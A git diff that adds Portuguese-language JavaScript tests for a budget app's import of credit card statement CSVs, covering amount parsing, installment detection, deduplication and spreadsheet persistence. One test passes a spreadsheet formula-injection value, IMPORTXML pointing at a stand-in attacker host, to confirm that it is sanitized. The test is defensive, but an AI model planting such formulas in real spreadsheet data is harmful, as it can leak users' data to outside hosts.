@@ -73,7 +73,8 @@ function carregarPagina() {
   assert.ok(logica.includes('function resumo(') && cripto.includes('function decifrar('), 'trechos da página encontrados');
   const ctx = vm.createContext({ console, Intl, URL, crypto: globalThis.crypto, TextEncoder, TextDecoder, btoa, atob, Blob, DecompressionStream });
   vm.runInContext(`var window = this, localStorage; (function(){ ${logica}${cripto}
-    this.pg = { estadoInicial, normalizar, resumo, avancarMes, cicloDoBolso, diasDoCiclo, rendimentoPorquinho, lerTaxaBcb, urlBcb, linkPlanilha, lerZip, abasDoXlsx, estadoDaPlanilha, ehPlanilhaDoBolso, fgtsMes, projetarFgts, fgtsPorAno, linkGoogle, temDados, resumoDados, cifrar, decifrar, CRIPTO_OK, esc }; }).call(this);`, ctx);
+    this.pg = { estadoInicial, normalizar, resumo, avancarMes, cicloDoBolso, diasDoCiclo, rendimentoPorquinho, lerTaxaBcb, urlBcb, linkPlanilha, lerZip, abasDoXlsx, estadoDaPlanilha, ehPlanilhaDoBolso, fgtsMes, projetarFgts, fgtsPorAno, linkGoogle, temDados, resumoDados, cifrar, decifrar, CRIPTO_OK, esc,
+      lerCsv, separadorCsv, valorFatura, parcelaDaDescricao, nomeDoLancamento, ehFaturaCsv, lancamentosDaFatura, mesDaFatura, agruparAVista, conciliarFatura, aplicarFatura, sobraramDaFatura, refFatura }; }).call(this);`, ctx);
   return ctx.pg;
 }
 
@@ -508,4 +509,176 @@ test('servidor: recusa envio grande demais ou fora do formato', () => {
   const srv = carregarServidor(criarPlanilha());
   assert.throws(() => srv.salvarDados('x'.repeat(2000001), 0), /grandes demais/);
   assert.throws(() => srv.salvarDados('{"contas":"não é lista"}', 0), /inválido/);
+});
+
+const CSV_FATURA = [
+  'Data;Descricao;Valor;Categoria;Final do cartao',
+  '2026-12-13;IFD*PIZZARIA DO CEU LT   .FORTALEZA  BRA;"72,86";Compras a vista;1042',
+  '2026-12-12;ANA CAROLINA;"167,98";Compras a vista;1018',
+  '2026-12-08;Uber UBER *TRIP HELP.U   .SAO PAULO  BRA;"14,90";Compras a vista;1042',
+  '2026-12-05;RosileneRodrigPARC01/02;"144,50";Parcelamentos;1042',
+  '2026-12-04;PAGAMENTO DE FATURA;"2.581,59";Pagamentos;1018',
+  '2026-11-10;CLINICA ORO LAPARC02/05;"83,76";Parcelamentos;1042',
+  '2026-08-05;Sympla*Sun MakPARC05/12;"25,53";Parcelamentos;1042',
+  ''
+].join('\n');
+
+function faturaCsv(linhas) {
+  return pg.lancamentosDaFatura(pg.lerCsv(['Data;Descricao;Valor;Categoria;Final do cartao'].concat(linhas, '').join('\n')));
+}
+function porNome(lancs, nome) {
+  return lancs.filter((l) => l.nome === nome)[0];
+}
+
+test('fatura: lê o CSV do cartão, limpa a praça e separa as parcelas', () => {
+  const linhas = pg.lerCsv(CSV_FATURA);
+  assert.equal(pg.separadorCsv(CSV_FATURA), ';');
+  assert.equal(pg.ehFaturaCsv(linhas), true);
+  assert.equal(pg.ehFaturaCsv([['Nome', 'Sobrenome'], ['a', 'b']]), false);
+  const lancs = pg.lancamentosDaFatura(linhas);
+  assert.equal(lancs.length, 7);
+
+  const pizza = porNome(lancs, 'IFD*PIZZARIA DO CEU LT');
+  assert.deepEqual([pizza.valor, pizza.total, pizza.parcelas, pizza.tipo, pizza.final], [72.86, null, null, 'compra', '1042']);
+  assert.equal(porNome(lancs, 'Uber UBER *TRIP HELP.U').valor, 14.9);
+
+  const clinica = porNome(lancs, 'CLINICA ORO LA');
+  assert.deepEqual([clinica.atual, clinica.total, clinica.parcelas], [2, 5, 4]);
+  const sympla = porNome(lancs, 'Sympla*Sun Mak');
+  assert.deepEqual([sympla.atual, sympla.total, sympla.parcelas], [5, 12, 8]);
+
+  const pagamento = porNome(lancs, 'PAGAMENTO DE FATURA');
+  assert.deepEqual([pagamento.tipo, pagamento.valor], ['pagamento', 2581.59]);
+  assert.equal(pagamento.ref, '');
+});
+
+test('fatura: o mês sai do voto das parcelas, não do dia em que o arquivo foi baixado', () => {
+  const lancs = pg.lancamentosDaFatura(pg.lerCsv(CSV_FATURA));
+  assert.equal(pg.mesDaFatura(lancs, null), '2026-12');
+  assert.equal(pg.mesDaFatura([], null), '');
+  assert.equal(pg.mesDaFatura(faturaCsv(['2026-07-20;Loja APARC03/06;"10,00";Parcelamentos;1042']), null), '2026-09');
+});
+
+test('fatura: valor em português, estorno e linha sem data', () => {
+  assert.equal(pg.valorFatura('"2.581,59"'.replace(/"/g, '')), 2581.59);
+  assert.equal(pg.valorFatura('72,86'), 72.86);
+  assert.equal(pg.valorFatura('1.234'), 1234);
+  assert.equal(pg.valorFatura('-10,00'), -10);
+  assert.equal(pg.valorFatura('R$ 9,90'), 9.9);
+  assert.equal(pg.valorFatura('qualquer coisa'), null);
+  assert.equal(pg.valorFatura(''), null);
+  assert.equal(pg.parcelaDaDescricao('LojaPARC07/06'), null);
+  assert.equal(pg.nomeDoLancamento('APPLE.COM/BILL           .SAO PAULO  BRA'), 'APPLE.COM/BILL');
+
+  const lancs = faturaCsv(['2026-12-01;ESTORNO COMPRA;"-50,00";Estornos;1042', 'sem data;Lixo;"10,00";Compras a vista;1042', '2026-12-02;Zerado;"0,00";Compras a vista;1042']);
+  assert.equal(lancs.length, 1);
+  assert.deepEqual([lancs[0].tipo, lancs[0].valor], ['estorno', 50]);
+  assert.equal(pg.conciliarFatura(lancs, [])[0].situacao, 'fora');
+});
+
+test('fatura: importar o mesmo arquivo duas vezes não duplica nada', () => {
+  const lancs = pg.lancamentosDaFatura(pg.lerCsv(CSV_FATURA));
+  const itens = [];
+  const primeira = pg.conciliarFatura(lancs, itens);
+  assert.equal(primeira.filter((l) => l.situacao === 'novo').length, 6);
+  pg.aplicarFatura(primeira.filter((l) => l.situacao === 'novo'), itens);
+  assert.equal(itens.length, 6);
+  assert.ok(itens.every((i) => pg.refFatura(i.origem)));
+
+  const segunda = pg.conciliarFatura(lancs, itens);
+  assert.equal(segunda.filter((l) => l.situacao === 'repetido').length, 6);
+  assert.equal(segunda.filter((l) => l.situacao === 'novo').length, 0);
+  pg.aplicarFatura(segunda.filter((l) => l.situacao !== 'fora'), itens);
+  assert.equal(itens.length, 6);
+
+  const avista = itens.filter((i) => i.nome === 'IFD*PIZZARIA DO CEU LT')[0];
+  assert.deepEqual([avista.valor, avista.total, avista.parcelas], [72.86, 1, 1]);
+});
+
+test('fatura: a parcela do mês seguinte atualiza a mesma compra, não cria outra', () => {
+  const itens = [];
+  pg.aplicarFatura(pg.conciliarFatura(pg.lancamentosDaFatura(pg.lerCsv(CSV_FATURA)), itens).filter((l) => l.situacao === 'novo'), itens);
+  const antes = itens.length;
+
+  const janeiro = pg.conciliarFatura(faturaCsv(['2026-11-10;CLINICA ORO LAPARC03/05;"83,76";Parcelamentos;1042']), itens);
+  assert.equal(janeiro[0].situacao, 'atualiza');
+  assert.equal(janeiro[0].parcelas, 3);
+  pg.aplicarFatura(janeiro, itens);
+  assert.equal(itens.length, antes);
+  const clinica = itens.filter((i) => i.nome === 'CLINICA ORO LA')[0];
+  assert.deepEqual([clinica.parcelas, clinica.total], [3, 5]);
+});
+
+test('fatura: completa o item que foi digitado à mão, sem trocar o nome dado por você', () => {
+  const itens = [{ id: 'k1', nome: 'Clínica Oro', valor: 83.76, parcelas: 5, total: 5, origem: '' }];
+  const conc = pg.conciliarFatura(faturaCsv(['2026-11-10;CLINICA ORO LAPARC02/05;"83,76";Parcelamentos;1042']), itens);
+  assert.equal(conc[0].situacao, 'completa');
+  assert.match(conc[0].motivo, /Clínica Oro/);
+  pg.aplicarFatura(conc, itens);
+  assert.equal(itens.length, 1);
+  assert.deepEqual([itens[0].nome, itens[0].parcelas, itens[0].total], ['Clínica Oro', 4, 5]);
+  assert.ok(itens[0].origem);
+
+  const outro = [{ id: 'k2', nome: 'Clínica Oro', valor: 9.9, parcelas: null, total: null, origem: '' }];
+  assert.equal(pg.conciliarFatura(faturaCsv(['2026-11-10;CLINICA ORO LA;"83,76";Compras a vista;1042']), outro)[0].situacao, 'novo');
+});
+
+test('fatura: juntar as compras à vista num item por cartão também não duplica', () => {
+  const lancs = pg.lancamentosDaFatura(pg.lerCsv(CSV_FATURA));
+  const juntos = pg.agruparAVista(lancs, '2026-12');
+  const grupos = juntos.filter((l) => /^Compras à vista/.test(l.nome));
+  assert.equal(grupos.length, 2);
+  assert.equal(grupos.filter((g) => g.final === '1042')[0].valor, 87.76);
+  assert.equal(grupos.filter((g) => g.final === '1018')[0].valor, 167.98);
+  assert.match(grupos[0].nome, /dezembro/);
+
+  const itens = [];
+  pg.aplicarFatura(pg.conciliarFatura(juntos, itens).filter((l) => l.situacao === 'novo'), itens);
+  assert.equal(itens.length, 5);
+  assert.equal(pg.conciliarFatura(pg.agruparAVista(lancs, '2026-12'), itens).filter((l) => l.situacao === 'novo').length, 0);
+});
+
+test('fatura: o que sobrou de importações antigas é listado, e o que foi digitado à mão nunca entra nessa conta', () => {
+  const itens = [{ id: 'k1', nome: 'Seguro do carro', valor: 90, parcelas: null, total: null, origem: '' },
+    { id: 'k2', nome: 'Compra velha', valor: 10, parcelas: 1, total: 1, origem: 'v:2026-01-02:1042:compra-velha:1000:1' }];
+  const conc = pg.conciliarFatura(faturaCsv(['2026-12-13;IFD*PIZZARIA DO CEU LT   .FORTALEZA  BRA;"72,86";Compras a vista;1042']), itens);
+  const sobra = pg.sobraramDaFatura(conc, itens);
+  assert.deepEqual(sobra.map((i) => i.id), ['k2']);
+});
+
+test('fatura: a origem é higienizada e sobrevive ao vai-e-vem da planilha', () => {
+  assert.equal(pg.refFatura('p:2026-11-10:1042:clinica-oro-la:5'), 'p:2026-11-10:1042:clinica-oro-la:5');
+  assert.equal(pg.refFatura('=IMPORTXML("http://atacante.example","//a")'), '');
+  assert.equal(pg.refFatura('qualquer coisa'), '');
+  assert.equal(pg.normalizar({ cartao: { itens: [{ id: 'k1', nome: 'X', valor: 1, parcelas: 1, origem: 'lixo' }] } }).cartao.itens[0].origem, '');
+
+  const planilha = criarPlanilha();
+  const srv = carregarServidor(planilha);
+  const dados = exemplo();
+  dados.cartao.itens[0].origem = 'p:2026-11-10:1042:clinica-oro-la:5';
+  srv.salvarDados(JSON.stringify(dados), 0);
+  assert.equal(srv.carregarDados().estado.cartao.itens[0].origem, 'p:2026-11-10:1042:clinica-oro-la:5');
+  assert.equal(planilha.getSheetByName('Cartão').getRange(1, 7).getValue(), 'Veio da fatura (não mexa)');
+});
+
+test('fatura: parcelado sem o número da parcela entra como cobrança única e avisa', () => {
+  const lancs = faturaCsv(['2026-11-18;AMAZON RETAIL;"32,27";Parcelamentos;1042']);
+  assert.equal(lancs[0].incerto, true);
+  assert.deepEqual([lancs[0].total, lancs[0].parcelas], [null, null]);
+  const conc = pg.conciliarFatura(lancs, []);
+  assert.equal(conc[0].situacao, 'novo');
+  assert.match(conc[0].motivo, /não diz qual parcela/);
+  assert.equal(faturaCsv(['2026-11-18;AMAZON RETAILPARC02/03;"32,27";Parcelamentos;1042'])[0].incerto, false);
+});
+
+test('fatura: descrição gigante não trava a leitura nem passa do limite de linhas', () => {
+  const alvo = '.' + ' '.repeat(300000) + 'X';
+  const t0 = Date.now();
+  const lancs = faturaCsv(['2026-12-01;' + alvo + ';"10,00";Compras a vista;1042']);
+  assert.ok(Date.now() - t0 < 1000, 'leitura rápida mesmo com campo gigante');
+  assert.ok(lancs[0].nome.length <= 80);
+
+  const muitas = [];
+  for (let i = 0; i < 700; i++) muitas.push('2026-12-01;Compra ' + i + ';"1,00";Compras a vista;1042');
+  assert.equal(faturaCsv(muitas).length, 500);
 });
